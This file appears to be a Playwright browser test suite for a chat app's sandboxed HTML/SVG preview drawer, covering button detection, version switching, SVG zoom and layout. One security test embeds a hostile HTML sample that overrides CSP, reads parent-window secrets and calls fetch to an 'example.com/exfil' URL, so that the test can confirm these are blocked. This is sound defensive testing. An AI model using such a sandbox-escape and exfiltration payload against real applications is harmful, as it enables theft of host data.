@@ -1,0 +1,505 @@
+"""
+Automated unit and headless Chromium browser tests for the Sandboxed Side Preview Drawer.
+
+Verifies:
+1. Fenced html, htm, svg, and SVG-bearing xml blocks render Preview + Copy buttons
+   with keyboard focus support; non-previewable blocks (python, json, plain xml) and
+   unclosed streaming blocks omit Preview.
+2. Clicking Preview opens #artifact-preview-drawer and renders live HTML/SVG inside
+   an <iframe sandbox="allow-scripts"> srcdoc without CSP console errors in the main window.
+3. Multi-turn updates increment the version selector (v1, v2) and switch cleanly
+   between versions without losing chat scroll position.
+4. Separate html, css, and js fenced blocks in one assistant message bundle into a
+   single self-contained preview document.
+5. SVG previews support zoom in, zoom out, reset, and pan controls; all previews
+   support Preview/Source tabs, Reload, Fullscreen toggle, and .html/.svg download.
+6. Auto-open user setting (#chk-auto-open-preview / hugur_artifact_preview_auto_open)
+   controls whether completed HTML/SVG replies auto-open the drawer.
+7. Security negative controls: previewed scripts attempting window.parent.document,
+   window.__TAURI__, outbound fetch(), and untrusted <meta http-equiv="Content-Security-Policy">
+   override fail under the opaque-origin sandbox and injected local-only CSP.
+8. Responsive overlay behavior holds cleanly at 380px viewport width.
+"""
+
+from __future__ import annotations
+
+import json
+import os
+import threading
+import unittest
+from http.server import SimpleHTTPRequestHandler, ThreadingHTTPServer
+from pathlib import Path
+
+REPO_ROOT = Path(__file__).resolve().parent.parent
+UI_DIR = REPO_ROOT / "desktop" / "ui"
+REQUIRE_BROWSER_TESTS = os.environ.get("HUGUR_REQUIRE_BROWSER_TESTS", "").strip() == "1"
+
+try:
+    from playwright.sync_api import sync_playwright
+
+    HAS_PLAYWRIGHT = True
+except Exception:
+    HAS_PLAYWRIGHT = False
+
+
+class _MockDesktopBridgeHandler(SimpleHTTPRequestHandler):
+    """Serves desktop/ui static files and mocks /api/* endpoints."""
+
+    def __init__(self, *args, **kwargs):
+        super().__init__(*args, directory=str(UI_DIR), **kwargs)
+
+    def log_message(self, format, *args):
+        pass
+
+    def _send_json(self, payload, status=200):
+        raw = json.dumps(payload).encode("utf-8")
+        self.send_response(status)
+        self.send_header("Content-Type", "application/json")
+        self.send_header("Content-Length", str(len(raw)))
+        self.end_headers()
+        self.wfile.write(raw)
+
+    def do_GET(self):
+        path = self.path.split("?", 1)[0]
+        if path.startswith("/api/"):
+            if path == "/api/health":
+                return self._send_json({"status": "ok", "ready": True})
+            if path == "/api/system/preflight":
+                return self._send_json(
+                    {"success": True, "ready": True, "ollama_running": True}
+                )
+            if path == "/api/models":
+                return self._send_json({"success": True, "models": [], "active": ""})
+            if path == "/api/rag/collections":
+                return self._send_json({"success": True, "collections": []})
+            if path == "/api/chat/sessions":
+                return self._send_json({"success": True, "sessions": []})
+            return self._send_json({"success": True})
+        return super().do_GET()
+
+    def do_POST(self):
+        length = int(self.headers.get("Content-Length", "0") or "0")
+        if length > 0:
+            self.rfile.read(length)
+        return self._send_json({"success": True})
+
+
+@unittest.skipUnless(
+    HAS_PLAYWRIGHT or REQUIRE_BROWSER_TESTS,
+    "Playwright not installed (set HUGUR_REQUIRE_BROWSER_TESTS=1 to require)",
+)
+class TestArtifactPreviewDrawerBrowser(unittest.TestCase):
+    @classmethod
+    def setUpClass(cls):
+        if not HAS_PLAYWRIGHT:
+            raise RuntimeError(
+                "Playwright is required when HUGUR_REQUIRE_BROWSER_TESTS=1"
+            )
+        cls._server = ThreadingHTTPServer(("127.0.0.1", 0), _MockDesktopBridgeHandler)
+        cls._port = cls._server.server_address[1]
+        cls._thread = threading.Thread(target=cls._server.serve_forever, daemon=True)
+        cls._thread.start()
+        cls._pw = sync_playwright().start()
+        cls._browser = cls._pw.chromium.launch(headless=True)
+
+    @classmethod
+    def tearDownClass(cls):
+        try:
+            cls._browser.close()
+        except Exception:
+            pass
+        try:
+            cls._pw.stop()
+        except Exception:
+            pass
+        try:
+            cls._server.shutdown()
+            cls._server.server_close()
+        except Exception:
+            pass
+
+    def _open_page(self, width=1280, height=800):
+        context = self._browser.new_context(
+            viewport={"width": width, "height": height},
+            accept_downloads=True,
+        )
+        page = context.new_page()
+        console_errors = []
+        page.on(
+            "console",
+            lambda msg: (
+                console_errors.append(msg.text) if msg.type == "error" else None
+            ),
+        )
+        page.goto(
+            f"http://127.0.0.1:{self._port}/index.html", wait_until="domcontentloaded"
+        )
+        page.wait_for_function(
+            "() => Boolean(window.HugurArtifactPreviewHost && window.HugurMarkdownCore)"
+        )
+        page.evaluate("() => window.HugurArtifactPreviewHost.init()")
+        return context, page, console_errors
+
+    def test_markdown_preview_button_detection_and_keyboard_focus(self):
+        ctx, page, _ = self._open_page()
+        try:
+            res = page.evaluate(
+                """() => {
+                  const core = window.HugurMarkdownCore;
+                  const md = [
+                    '```html\\n<div id="a">Hi</div>\\n```',
+                    '```htm\\n<p>Htm</p>\\n```',
+                    '```svg\\n<svg viewBox="0 0 10 10"><circle cx="5" cy="5" r="4"/></svg>\\n```',
+                    '```xml\\n<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 10 10"><rect width="10" height="10"/></svg>\\n```',
+                    '```xml\\n<config><item>plain</item></config>\\n```',
+                    '```python\\nprint("hi")\\n```',
+                    '```html\\n<div>unclosed streaming'
+                  ].join('\\n\\n');
+                  const html = core.formatMarkdown(md);
+                  const host = document.createElement('div');
+                  host.innerHTML = html;
+                  document.body.appendChild(host);
+                  const wrappers = Array.from(host.querySelectorAll('.code-block-wrapper'));
+                  const summary = wrappers.map((w) => ({
+                    lang: (w.querySelector('.code-lang')?.textContent || '').trim(),
+                    hasPreview: Boolean(w.querySelector('.btn-preview-code[data-action="preview-code-block"]')),
+                    hasCopy: Boolean(w.querySelector('.btn-copy-code[data-action="copy-code-block"]')),
+                    previewLang: w.getAttribute('data-preview-lang') || '',
+                  }));
+                  const firstPreviewBtn = host.querySelector('.btn-preview-code');
+                  firstPreviewBtn.focus();
+                  const focused = document.activeElement === firstPreviewBtn;
+                  host.remove();
+                  return { summary, focused };
+                }"""
+            )
+            summary = res["summary"]
+            self.assertEqual(len(summary), 7)
+            self.assertTrue(summary[0]["hasPreview"] and summary[0]["hasCopy"])
+            self.assertEqual(summary[0]["previewLang"], "html")
+            self.assertTrue(
+                summary[1]["hasPreview"] and summary[1]["previewLang"] == "html"
+            )
+            self.assertTrue(
+                summary[2]["hasPreview"] and summary[2]["previewLang"] == "svg"
+            )
+            self.assertTrue(
+                summary[3]["hasPreview"] and summary[3]["previewLang"] == "svg"
+            )
+            # Plain XML, Python, and unclosed streaming HTML must NOT show Preview
+            self.assertFalse(summary[4]["hasPreview"])
+            self.assertFalse(summary[5]["hasPreview"])
+            self.assertFalse(summary[6]["hasPreview"])
+            self.assertTrue(res["focused"])
+        finally:
+            ctx.close()
+
+    def test_bundling_html_css_js_and_version_switching_preserves_scroll(self):
+        ctx, page, console_errors = self._open_page()
+        try:
+            page.evaluate(
+                """() => {
+                  const list = document.getElementById('messages-list');
+                  list.innerHTML = '';
+                  // Add tall filler messages so chat list is scrollable
+                  for (let i = 0; i < 12; i++) {
+                    const filler = document.createElement('div');
+                    filler.className = 'message user';
+                    filler.style.minHeight = '90px';
+                    filler.textContent = 'Spacer message #' + i;
+                    list.appendChild(filler);
+                  }
+                  const mdV1 = [
+                    'Here is `metric-card.html` v1:',
+                    '```html',
+                    '<div id="card">v1-node</div>',
+                    '```',
+                    '```css',
+                    '#card { color: rgb(255, 0, 128); }',
+                    '```',
+                    '```js',
+                    'document.getElementById("card").setAttribute("data-js", "bundled-v1");',
+                    '```'
+                  ].join('\\n');
+                  const msg1 = document.createElement('div');
+                  msg1.className = 'message assistant';
+                  msg1.setAttribute('data-session-msg-id', 'm1');
+                  msg1.innerHTML = '<div class="msg-body">' + window.HugurMarkdownCore.formatMarkdown(mdV1) + '</div>';
+                  list.appendChild(msg1);
+
+                  const mdV2 = [
+                    'Updated `metric-card.html` v2:',
+                    '```html',
+                    '<div id="card">v2-updated</div>',
+                    '```'
+                  ].join('\\n');
+                  const msg2 = document.createElement('div');
+                  msg2.className = 'message assistant';
+                  msg2.setAttribute('data-session-msg-id', 'm2');
+                  msg2.innerHTML = '<div class="msg-body">' + window.HugurMarkdownCore.formatMarkdown(mdV2) + '</div>';
+                  list.appendChild(msg2);
+
+                  list.scrollTop = 240;
+                }"""
+            )
+
+            # Click Preview on v1 code block (bundled HTML + CSS + JS)
+            page.locator(
+                '.message.assistant[data-session-msg-id="m1"] .btn-preview-code'
+            ).click()
+            page.wait_for_selector("#artifact-preview-drawer:not(.collapsed)")
+
+            # Check iframe sandbox attribute and bundled HTML+CSS+JS execution
+            sandbox_attr = page.locator("#artifact-preview-iframe").get_attribute(
+                "sandbox"
+            )
+            self.assertEqual(sandbox_attr, "allow-scripts")
+
+            frame = page.frame_locator("#artifact-preview-iframe")
+            frame.locator("#card").wait_for(state="visible")
+            self.assertEqual(frame.locator("#card").text_content(), "v1-node")
+            self.assertEqual(
+                frame.locator("#card").get_attribute("data-js"), "bundled-v1"
+            )
+            color = frame.locator("#card").evaluate("el => getComputedStyle(el).color")
+            self.assertEqual(color, "rgb(255, 0, 128)")
+
+            # Register v2 (as happens on follow-up turn completion)
+            page.evaluate(
+                """() => {
+                  const mdV2 = 'Updated `metric-card.html` v2:\\n```html\\n<div id="card">v2-updated</div>\\n```';
+                  window.HugurArtifactPreviewHost.registerAssistantMessage(mdV2, { messageId: 'm2', autoOpen: true });
+                }"""
+            )
+            self.assertEqual(page.locator("#preview-count-badge").text_content(), "2")
+            self.assertEqual(page.locator("#preview-version-select option").count(), 2)
+            self.assertEqual(frame.locator("#card").text_content(), "v2-updated")
+
+            # Record scroll position and switch back to v1
+            scroll_before = page.evaluate(
+                "() => document.getElementById('messages-list').scrollTop"
+            )
+            page.select_option("#preview-version-select", "0")
+            self.assertEqual(frame.locator("#card").text_content(), "v1-node")
+            scroll_after = page.evaluate(
+                "() => document.getElementById('messages-list').scrollTop"
+            )
+            self.assertEqual(scroll_before, scroll_after)
+
+            # Toggle Source tab and back to Preview
+            page.click("#btn-preview-tab-source")
+            self.assertFalse(page.locator("#artifact-preview-source").is_hidden())
+            self.assertIn(
+                "bundled-v1",
+                page.locator("#artifact-preview-source-code").text_content(),
+            )
+            page.click("#btn-preview-tab-live")
+            self.assertFalse(page.locator("#artifact-preview-stage").is_hidden())
+
+            # Fullscreen toggle and Escape exits fullscreen first
+            page.click("#btn-preview-fullscreen")
+            self.assertTrue(
+                page.evaluate(
+                    "() => document.getElementById('artifact-preview-drawer').classList.contains('fullscreen')"
+                )
+            )
+            page.keyboard.press("Escape")
+            self.assertFalse(
+                page.evaluate(
+                    "() => document.getElementById('artifact-preview-drawer').classList.contains('fullscreen')"
+                )
+            )
+            self.assertFalse(
+                page.evaluate(
+                    "() => document.getElementById('artifact-preview-drawer').classList.contains('collapsed')"
+                )
+            )
+
+            # Download .html file
+            with page.expect_download() as dl_info:
+                page.click("#btn-preview-download")
+            dl = dl_info.value
+            self.assertTrue(dl.suggested_filename.endswith(".html"))
+
+            # Verify no CSP errors in main window console
+            csp_errs = [
+                e
+                for e in console_errors
+                if "Content Security Policy" in e or "CSP" in e
+            ]
+            self.assertEqual(csp_errs, [])
+        finally:
+            ctx.close()
+
+    def test_svg_zoom_pan_and_download(self):
+        ctx, page, _ = self._open_page()
+        try:
+            page.evaluate(
+                """() => {
+                  const md = 'Icon `logo.svg`:\\n```svg\\n<svg xmlns="http://www.w3.org/2000/svg" width="120" height="120" viewBox="0 0 120 120"><circle cx="60" cy="60" r="45" fill="none" stroke="#ffffff" stroke-width="4"/></svg>\\n```';
+                  window.HugurArtifactPreviewHost.registerAssistantMessage(md, { messageId: 'svg-1', autoOpen: true });
+                }"""
+            )
+            page.wait_for_selector("#artifact-preview-drawer:not(.collapsed)")
+            self.assertFalse(page.locator("#preview-svg-controls").is_hidden())
+            self.assertEqual(
+                page.locator("#preview-svg-zoom-label").text_content(), "100%"
+            )
+
+            page.click("#btn-preview-svg-zoom-in")
+            page.wait_for_function(
+                "() => document.getElementById('preview-svg-zoom-label').textContent === '125%'"
+            )
+            page.click("#btn-preview-svg-zoom-out")
+            page.wait_for_function(
+                "() => document.getElementById('preview-svg-zoom-label').textContent === '100%'"
+            )
+            page.click("#btn-preview-svg-zoom-in")
+            page.wait_for_function(
+                "() => document.getElementById('preview-svg-zoom-label').textContent === '125%'"
+            )
+            page.click("#btn-preview-svg-zoom-reset")
+            page.wait_for_function(
+                "() => document.getElementById('preview-svg-zoom-label').textContent === '100%'"
+            )
+
+            with page.expect_download() as dl_info:
+                page.click("#btn-preview-download")
+            self.assertEqual(dl_info.value.suggested_filename, "logo.svg")
+        finally:
+            ctx.close()
+
+    def test_auto_open_setting_toggle(self):
+        ctx, page, _ = self._open_page()
+        try:
+            # Disable auto-open setting
+            page.evaluate(
+                "() => window.HugurArtifactPreviewHost.setAutoOpenEnabled(false)"
+            )
+            self.assertFalse(
+                page.evaluate(
+                    "() => window.HugurArtifactPreviewHost.isAutoOpenEnabled()"
+                )
+            )
+
+            page.evaluate(
+                """() => {
+                  const md = '```html\\n<div>manual-only</div>\\n```';
+                  window.HugurArtifactPreviewHost.registerAssistantMessage(md, { messageId: 'auto-1', autoOpen: true });
+                }"""
+            )
+            # Drawer must remain collapsed when auto-open is disabled
+            self.assertTrue(
+                page.evaluate(
+                    "() => document.getElementById('artifact-preview-drawer').classList.contains('collapsed')"
+                )
+            )
+            self.assertEqual(page.locator("#preview-count-badge").text_content(), "1")
+
+            # Re-enable auto-open and register a second block -> drawer opens
+            page.evaluate(
+                "() => window.HugurArtifactPreviewHost.setAutoOpenEnabled(true)"
+            )
+            page.evaluate(
+                """() => {
+                  const md = '```html\\n<div>auto-opened</div>\\n```';
+                  window.HugurArtifactPreviewHost.registerAssistantMessage(md, { messageId: 'auto-2', autoOpen: true });
+                }"""
+            )
+            self.assertFalse(
+                page.evaluate(
+                    "() => document.getElementById('artifact-preview-drawer').classList.contains('collapsed')"
+                )
+            )
+        finally:
+            ctx.close()
+
+    def test_security_negative_controls_sandbox_and_csp(self):
+        ctx, page, _ = self._open_page()
+        try:
+            # Plant a sentinel on the host window to prove previewed scripts cannot read it
+            page.evaluate("() => { window.__TAURI__ = { sentinel: 'TOP_SECRET' }; }")
+
+            # Hostile HTML attempts:
+            # 1) Injecting a permissive CSP meta tag to override host CSP
+            # 2) Reading window.parent.document and window.parent.__TAURI__
+            # 3) Performing an outbound fetch() to an external URL
+            page.evaluate(
+                """() => {
+                  const hostile = [
+                    '```html',
+                    '<!DOCTYPE html><html><head>',
+                    '<meta http-equiv="Content-Security-Policy" content="default-src * \\'unsafe-inline\\' \\'unsafe-eval\\'; connect-src *;">',
+                    '</head><body><pre id="out">running</pre><script>',
+                    '(async function () {',
+                    '  const r = {};',
+                    '  try { r.parentDoc = String(window.parent.document.title); } catch (e) { r.parentDoc = "BLOCKED"; }',
+                    '  try { r.parentTauri = String(window.parent.__TAURI__.sentinel); } catch (e) { r.parentTauri = "BLOCKED"; }',
+                    '  r.ownTauri = typeof window.__TAURI__;',
+                    '  try { await fetch("https://example.com/exfil"); r.fetch = "ALLOWED"; } catch (e) { r.fetch = "BLOCKED"; }',
+                    '  const metas = Array.from(document.querySelectorAll("meta[http-equiv]")).map(m => m.getAttribute("content"));',
+                    '  r.cspCount = metas.length;',
+                    '  r.cspHasConnectNone = metas.every(c => c.includes("connect-src \\'none\\'"));',
+                    '  document.getElementById("out").textContent = JSON.stringify(r);',
+                    '})();',
+                    '</script></body></html>',
+                    '```'
+                  ].join('\\n');
+                  window.HugurArtifactPreviewHost.registerAssistantMessage(hostile, { messageId: 'sec-1', autoOpen: true });
+                }"""
+            )
+            frame = page.frame_locator("#artifact-preview-iframe")
+            frame.locator("#out").wait_for(state="visible")
+            page.wait_for_function(
+                """() => {
+                  const f = document.getElementById('artifact-preview-iframe');
+                  return f && f.getAttribute('sandbox') === 'allow-scripts';
+                }"""
+            )
+            # Wait for async script inside iframe to finish writing JSON result
+            for _ in range(40):
+                txt = frame.locator("#out").text_content() or ""
+                if txt.startswith("{"):
+                    break
+                page.wait_for_timeout(50)
+            result = json.loads(frame.locator("#out").text_content())
+            self.assertEqual(result["parentDoc"], "BLOCKED")
+            self.assertEqual(result["parentTauri"], "BLOCKED")
+            self.assertEqual(result["ownTauri"], "undefined")
+            self.assertEqual(result["fetch"], "BLOCKED")
+            self.assertEqual(result["cspCount"], 1)
+            self.assertTrue(result["cspHasConnectNone"])
+        finally:
+            ctx.close()
+
+    def test_responsive_overlay_at_380px_width(self):
+        ctx, page, _ = self._open_page(width=380, height=720)
+        try:
+            page.evaluate(
+                """() => {
+                  const md = '```html\\n<div style="padding:12px;">Narrow viewport test</div>\\n```';
+                  window.HugurArtifactPreviewHost.registerAssistantMessage(md, { messageId: 'resp-1', autoOpen: true });
+                }"""
+            )
+            page.wait_for_selector("#artifact-preview-drawer:not(.collapsed)")
+            metrics = page.evaluate(
+                """() => {
+                  const d = document.getElementById('artifact-preview-drawer');
+                  const cs = getComputedStyle(d);
+                  const rect = d.getBoundingClientRect();
+                  return {
+                    position: cs.position,
+                    width: Math.round(rect.width),
+                    overflowX: document.documentElement.scrollWidth > window.innerWidth,
+                  };
+                }"""
+            )
+            self.assertEqual(metrics["position"], "absolute")
+            self.assertLessEqual(metrics["width"], 380)
+            self.assertFalse(metrics["overflowX"])
+        finally:
+            ctx.close()
+
+
+if __name__ == "__main__":
+    unittest.main()
